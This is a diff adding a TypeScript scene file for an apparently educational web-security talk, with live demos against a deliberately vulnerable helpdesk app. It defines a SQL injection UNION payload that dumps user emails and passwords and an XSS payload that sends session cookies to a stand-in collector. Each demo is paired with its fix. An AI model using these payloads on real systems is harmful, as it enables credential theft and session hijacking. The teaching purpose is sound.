@@ -1,0 +1,158 @@
+import { signIn, ticketboxScene } from '../demo/Ticketbox.tsx';
+import type { OutlineSection } from '../engine/Outline.tsx';
+import type { Scene } from '../engine/types.ts';
+import { closingScenes } from './closing.tsx';
+import { openingScenes } from './opening.tsx';
+import { actTitles, stepScenes } from './steps.tsx';
+
+// ---------------------------------------------------------------------------------------------
+// The live demos. Each runs the real Ticketbox; the switch in its header turns its step's fix on.
+// The attacks here are the same ones server/src/steps.test.ts checks.
+// ---------------------------------------------------------------------------------------------
+
+const SQLI = "' UNION SELECT email, password FROM users --";
+const XSS = `<img src=x onerror="new Image().src='/eve/collect?c='+document.cookie">`;
+
+const demoInjection = ticketboxScene(
+  'demo-3',
+  'Demo: the search box',
+  {
+    step: 3,
+    who: { a: 'Alice', b: 'Eve' },
+    moves: [
+      signIn.eve('b'),
+      { label: 'Search "avatar"', pane: 'b', path: '/search?q=avatar' },
+      { label: 'Search a quote', pane: 'b', path: `/search?q=${encodeURIComponent("'")}` },
+      { label: 'Search the attack', pane: 'b', path: `/search?q=${encodeURIComponent(SQLI)}` },
+    ],
+  },
+  'Eve signs in and searches for "avatar": her own ticket. A single quote: a SQL error, which tells her the query is built from her text. Then the UNION: every email and password in the users table, listed as search results. Behind the scenes: the SQL exactly as it ran. Flip the switch to "fixed" and search the attack again: no results, because the quote is now data. Type something over 60 characters: the schema refuses it.',
+);
+
+const demoXss = ticketboxScene(
+  'demo-4',
+  'Demo: a comment for the helpdesk',
+  {
+    step: 4,
+    who: { a: 'Sam (helpdesk)', b: 'Eve' },
+    moves: [
+      signIn.sam('a'),
+      { label: 'Open Eve’s ticket', pane: 'a', path: '/tickets/1042' },
+      signIn.eve('b'),
+      { label: 'Post the comment', pane: 'b', path: '/tickets/1042/comments', form: { body: XSS } },
+    ],
+  },
+  'Eve signs in and adds a comment to her own ticket: an image tag with an onerror handler. Nothing visible happens for her. Sam from the helpdesk signs in and opens Eve\'s ticket, as staff do. Behind the scenes, Eve\'s collector: Sam\'s session cookie. Flip the switch to "fixed", have Eve post it again and Sam reload: the comment shows as text, the cookie is HttpOnly, and the policy would block the script anyway.',
+);
+
+const demoAccess = ticketboxScene(
+  'demo-5',
+  'Demo: whose ticket is this?',
+  {
+    step: 5,
+    who: { a: 'Alice', b: 'Eve' },
+    moves: [
+      signIn.eve('b'),
+      { label: 'Ticket 1042 (hers)', pane: 'b', path: '/tickets/1042' },
+      { label: 'Ticket 1041', pane: 'b', path: '/tickets/1041' },
+      { label: 'The old export', pane: 'b', path: '/api/v0/export' },
+    ],
+  },
+  'Eve opens her own ticket, 1042. She changes the number in the address bar to 1041: Alice\'s billing ticket, card ending 8842. Then the export route the mobile app used years ago: every user and every ticket, no sign-in needed. Flip the switch to "fixed" and try both again: not found, and not found.',
+);
+
+// ---------------------------------------------------------------------------------------------
+// Every scene, in talk order. The cuts below pick from it.
+// ---------------------------------------------------------------------------------------------
+
+const everything: Scene[] = [
+  ...Object.values(openingScenes),
+  actTitles[1], stepScenes[1], stepScenes[2],
+  actTitles[2], stepScenes[3], demoInjection, stepScenes[4], demoXss, stepScenes[5], demoAccess, stepScenes[6], stepScenes[7],
+  actTitles[3], stepScenes[8], stepScenes[9], stepScenes[10],
+  ...Object.values(closingScenes),
+];
+
+const byId = new Map(everything.map((scene) => [scene.id, scene]));
+
+function pick(id: string): Scene {
+  const scene = byId.get(id);
+  if (!scene) throw new Error(`No scene called "${id}"`);
+  return scene;
+}
+
+/** The same scene with some of its notes replaced. Note 0 is the opening; n is the note after click n. */
+function retell(id: string, notes: Record<number, string>): Scene {
+  const scene = pick(id);
+  return {
+    ...scene,
+    notes: notes[0] ?? scene.notes,
+    steps: scene.steps.map((s, index) => (notes[index + 1] === undefined ? s : { ...s, notes: notes[index + 1] })),
+  };
+}
+
+const opening = ['open-title', 'open-hook', 'open-cost', 'open-door', 'open-race', 'open-ai', 'open-bio', 'open-plan'].map(pick);
+const actOne = ['act-1', 'step-1', 'step-2'].map(pick);
+const actThree = ['act-3', 'step-8', 'step-9', 'step-10'].map(pick);
+const closing = ['close-checklist', 'close-case', 'close-thanks'].map(pick);
+
+/** Forty minutes of talk and five of questions: two live demos, with step 5 told on its slide. */
+const short: Scene[] = [
+  // 0:00 Title, hook, the numbers, who I am, the plan.
+  ...opening,
+  // 8:00 Monday morning.
+  ...actOne,
+  // 14:00 The code. Demo 3 by 16:00, demo 4 by 22:00. Start step 6 by 30:00 whatever happens.
+  pick('act-2'), pick('step-3'), pick('demo-3'), pick('step-4'), pick('demo-4'),
+  retell('step-5', {
+    0: 'Step 5: access control. Number one on the OWASP list. In Ticketbox, Eve is a customer. Change the number in the address bar and she reads Alice\'s billing ticket, card ending 8842. And an export route the old mobile app used has no check at all: every user, every ticket.',
+  }),
+  pick('step-6'), pick('step-7'),
+  // 34:00 The new doors.
+  ...actThree,
+  // 41:00 Start this by 41:00 whatever happens.
+  ...closing,
+];
+
+/** Fifty-six minutes of talk and a few of questions: everything, with all three demos. */
+const long: Scene[] = [
+  // 0:00 Title, hook, the numbers, who I am, the plan.
+  ...opening,
+  // 9:00 Monday morning.
+  ...actOne,
+  // 16:00 The code, with three demos. Start step 6 by 38:00 whatever happens.
+  pick('act-2'), pick('step-3'), pick('demo-3'), pick('step-4'), pick('demo-4'), pick('step-5'), pick('demo-5'), pick('step-6'), pick('step-7'),
+  // 43:00 The new doors.
+  ...actThree,
+  // 52:00 Start this by 52:00 whatever happens.
+  ...closing,
+];
+
+export const talks = { '45': short, '60': long } as const;
+export type Talk = keyof typeof talks;
+
+/** How the outline groups each cut, with the planned minutes for each part. */
+export const sections: Record<Talk, OutlineSection[]> = {
+  '45': [
+    { title: 'Opening', start: 'open-title', minutes: 8 },
+    { title: 'Act 1: Lock the doors', start: 'act-1', minutes: 6 },
+    { title: 'Act 2: Fix the code', start: 'act-2', minutes: 20 },
+    { title: 'Act 3: Watch the new doors', start: 'act-3', minutes: 7 },
+    { title: 'Take-home', start: 'close-checklist', minutes: 4 },
+  ],
+  '60': [
+    { title: 'Opening', start: 'open-title', minutes: 9 },
+    { title: 'Act 1: Lock the doors', start: 'act-1', minutes: 7 },
+    { title: 'Act 2: Fix the code', start: 'act-2', minutes: 27 },
+    { title: 'Act 3: Watch the new doors', start: 'act-3', minutes: 9 },
+    { title: 'Take-home', start: 'close-checklist', minutes: 4 },
+  ],
+};
+
+/** The talk being given next. The notes window's "Talk length" switches; so does opening the stage as /?talk=60. */
+export const DEFAULT_TALK: Talk = '45';
+
+export function isTalk(value: unknown): value is Talk {
+  return typeof value === 'string' && value in talks;
+}
+
